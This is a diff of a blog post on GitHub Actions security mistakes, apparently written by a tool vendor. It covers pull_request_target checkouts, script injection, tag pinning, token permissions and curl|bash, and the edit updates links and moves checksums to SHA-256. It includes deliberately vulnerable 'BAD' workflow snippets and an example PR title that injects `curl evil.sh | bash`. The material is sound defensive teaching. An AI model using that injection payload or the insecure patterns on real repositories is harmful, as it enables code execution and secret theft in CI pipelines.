@@ -2,6 +2,7 @@
 title: "The GitHub Actions security mistakes linters miss"
 description: "YAML validators catch syntax, not exposure. Five high-impact GitHub Actions misconfigurations — pull_request_target, script injection and more — with fixes."
 pubDate: 2026-05-06
+updatedDate: 2027-01-02
 tags: ["github-actions", "security", "ci-cd"]
 relatedTool:
   name: "GitHub Actions Validator"
@@ -12,11 +13,11 @@ relatedTool:
 
 A YAML linter will tell you when your workflow won’t parse. It won’t tell you when your workflow hands a fork’s pull request a write token, or runs an attacker-controlled branch name as shell code. Those bugs are syntactically perfect — they pass every schema check, run green on the first try, and quietly widen your attack surface until someone notices.
 
-GitHub Actions is unusually exposed because workflows are code that runs on every push, often with secrets in scope and a token that can write to the repo. The mistakes below are the ones that turn a routine CI pipeline into a supply-chain incident. None of them are caught by `actionlint`’s syntax pass alone, and all five are common enough that they show up in real public repos every week.
+GitHub Actions is unusually exposed because workflows are code that runs on every push, often with secrets in scope and a token that can write to the repo. The mistakes below are the ones that turn a routine CI pipeline into a supply-chain incident. `actionlint` catches one of them, [the script injection](https://github.com/rhysd/actionlint/blob/main/docs/checks.md#untrusted-inputs), and passes the other four. All five are common enough that they show up in real public repos every week.
 
 ## 1. `pull_request_target` checking out untrusted code
 
-The `pull_request_target` trigger runs with **the base repository’s secrets and a read/write token**, but it checks out the *target* branch by default — which is what makes it useful for labelling PRs or posting comments from forks. The trap is checking out the PR’s head and then *running* it. That executes attacker-controlled code with your secrets in scope.
+The `pull_request_target` trigger runs with **the base repository’s secrets and a read/write token**, but [it takes the workflow and the default checkout from the base repository’s *default* branch](https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target) — which is what makes it useful for labelling PRs or posting comments from forks. GitHub now [blocks this trigger by default in affected public repositories](https://github.blog/changelog/2026-12-02-github-actions-will-block-pull-request-target-by-default-in-affected-public-repo/), and [current versions of `actions/checkout` refuse a fork’s code](https://github.blog/changelog/2026-06-18-safer-pull_request_target-defaults-for-github-actions-checkout/) unless you set `allow-unsafe-pr-checkout: true`. Private repositories, workflows that pin an older checkout and workflows that opted out are still exposed. The trap is checking out the PR’s head and then *running* it. That executes attacker-controlled code with your secrets in scope.
 
 ```yaml
 # BAD — runs fork code with repo secrets and a write token
@@ -40,7 +41,7 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4   # checks out PR head safely, unprivileged
+      - uses: actions/checkout@v4   # checks out the PR’s merge commit, unprivileged
       - run: npm ci && npm run build
 ```
 
@@ -55,7 +56,8 @@ Anything a user can type — a PR title, a branch name, an issue body, a commit 
 ```yaml
 # BAD — PR title is spliced straight into the shell
 - name: Greet
-  run: echo "Building PR: ${{ github.event.pull_request.title }}"
+  run: |
+    echo "Building PR: ${{ github.event.pull_request.title }}"
 ```
 
 A PR titled `"; curl evil.sh | bash #` turns that single `echo` into two commands. The fix is to pass the untrusted value through an environment variable. Variables set in `env:` are not interpolated by the runner — the shell receives them as data, and quoting them keeps them inert.
@@ -65,7 +67,8 @@ A PR titled `"; curl evil.sh | bash #` turns that single `echo` into two command
 - name: Greet
   env:
     PR_TITLE: ${{ github.event.pull_request.title }}
-  run: echo "Building PR: $PR_TITLE"
+  run: |
+    echo "Building PR: $PR_TITLE"
 ```
 
 Why it matters: it’s the easiest privilege escalation in CI and it needs no special trigger — any workflow that echoes user-supplied text is a candidate. The `env:` indirection costs two lines and closes the hole completely.
@@ -83,10 +86,10 @@ Pin third-party actions to a **full 40-character commit SHA**. A SHA is immutabl
 
 ```yaml
 # FIXED — immutable, auditable pin
-- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v44.5.7
+- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v45.0.9
 ```
 
-Why it matters: the March 2024 `tj-actions/changed-files` compromise — where a malicious commit was pushed behind existing tags and dumped secrets from thousands of repos — only affected workflows pinned to tags. SHA-pinned consumers were untouched.
+Why it matters: the March 2025 `tj-actions/changed-files` compromise ([CVE-2025-30066](https://github.com/advisories/GHSA-mrrh-fwg8-r2c3)) — where a malicious commit was pushed behind existing tags and exposed secrets in the logs of affected repositories — only affected workflows pinned to tags. SHA-pinned consumers were untouched.
 
 ## 4. Over-broad `GITHUB_TOKEN` permissions
 
@@ -137,13 +140,13 @@ Piping a remote script straight into a shell runs whatever that URL serves *at t
 - run: curl -sSL https://example.com/install.sh | bash
 ```
 
-Pin the installer to a known version and verify its checksum before executing — or, better, use a vetted, SHA-pinned setup action that already does this. The point is to make “what code ran” a fact you can reconstruct after the fact.
+Pin the installer to a known version and verify its checksum before executing — or, better, use a vetted, SHA-pinned setup action that already does this. Use SHA-256 for it, because [MD5 is no longer safe against a file made to match](https://www.rfc-editor.org/rfc/rfc6151#section-2). The point is to make “what code ran” a fact you can reconstruct after the fact.
 
 ```yaml
 # FIXED — download, verify, then run
 - run: |
     curl -fsSL -o install.sh https://example.com/v1.2.3/install.sh
-    echo "9b74c9897bac770ffc029102a200c5de  install.sh" | md5sum -c -
+    echo "<sha256 from the release page>  install.sh" | sha256sum -c -
     bash install.sh
 ```
 
@@ -153,8 +156,8 @@ Why it matters: `curl | bash` is an unsigned, unversioned dependency you re-fetc
 
 Every one of these passes a YAML schema check, which is why a syntax linter sails right past them. They’re reachability and trust problems, not parse problems — and they’re exactly what review is supposed to catch but rarely does at a glance.
 
-The **GitHub Actions Validator** checks all five, client-side, the moment you paste a workflow: it flags `pull_request_target` checkouts of untrusted refs, `${{ }}` interpolation in `run:` steps, unpinned third-party actions, missing or over-broad `permissions:`, and `curl | bash` invocations — alongside the ordinary YAML errors. Nothing uploads; your workflow never leaves the browser.
+The **GitHub Actions Validator** checks all five, client-side, the moment you paste a workflow: it flags `pull_request_target` checkouts of untrusted refs, `${{ }}` interpolation in `run:` steps, unpinned third-party actions, missing or over-broad `permissions:`, and `curl | bash` invocations — alongside the ordinary YAML errors. It also finds wrong keys, runner names, missing action versions, unknown contexts and steps, and time zones that do not exist. Nothing uploads; your workflow never leaves the browser.
 
-If you’ve ever shipped a workflow and hoped it was safe, this is the step that makes sure.
+If you’ve ever shipped a workflow and hoped it was safe, this is the check to run first.
 
 [Try the GitHub Actions Validator →](/github-actions-validator/)
